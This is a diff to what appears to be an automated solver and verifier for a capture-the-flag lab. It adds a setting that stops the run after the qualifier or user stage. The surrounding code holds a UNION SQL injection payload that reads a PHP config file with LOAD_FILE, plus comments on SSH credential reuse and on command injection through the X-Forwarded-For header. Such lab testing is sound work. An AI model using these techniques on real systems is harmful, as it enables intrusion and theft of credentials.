@@ -15,6 +15,9 @@ BASE = f"http://{HOST}"
 EXPECTED_QUALIFIER = os.environ["EXPECTED_QUALIFIER"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+STAGE = os.environ.get("UNION_STAGE", "root")
+if STAGE not in {"qualifier", "user", "root"}:
+    raise SystemExit("UNION_STAGE must be qualifier, user or root")
 COOKIES = http.cookiejar.CookieJar()
 HTTP = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(COOKIES))
 
@@ -60,6 +63,9 @@ def main() -> None:
     if qualifier != EXPECTED_QUALIFIER:
         raise RuntimeError("database qualifier does not match the generated Challenge answer")
     print("PASS: Challenge 01 — genuine UNION SQLi returned the exact qualifier Flag", flush=True)
+    if STAGE == "qualifier":
+        print("PASS: UHC Qualifier completed from a fresh target instance", flush=True)
+        return
 
     # Challenge 02: native MariaDB FILE privilege reads the real PHP config.
     file_payload = "missing-player' UNION SELECT LOAD_FILE('/var/www/html/config.php')-- -"
@@ -97,6 +103,9 @@ def main() -> None:
     if "uhc" not in ssh.stdout or EXPECTED_USER not in ssh.stdout:
         raise RuntimeError("SSH credential reuse did not return the exact User Flag")
     print("PASS: Challenge 02 — disclosed credential reused over real SSH for exact User Flag", flush=True)
+    if STAGE == "user":
+        print("PASS: Hidden Credentials completed from a fresh target instance", flush=True)
+        return
 
     # Challenge 03: X-Forwarded-For is concatenated into the real system() command.
     # The authenticated PHP session is retained by the same HTTP cookie jar.
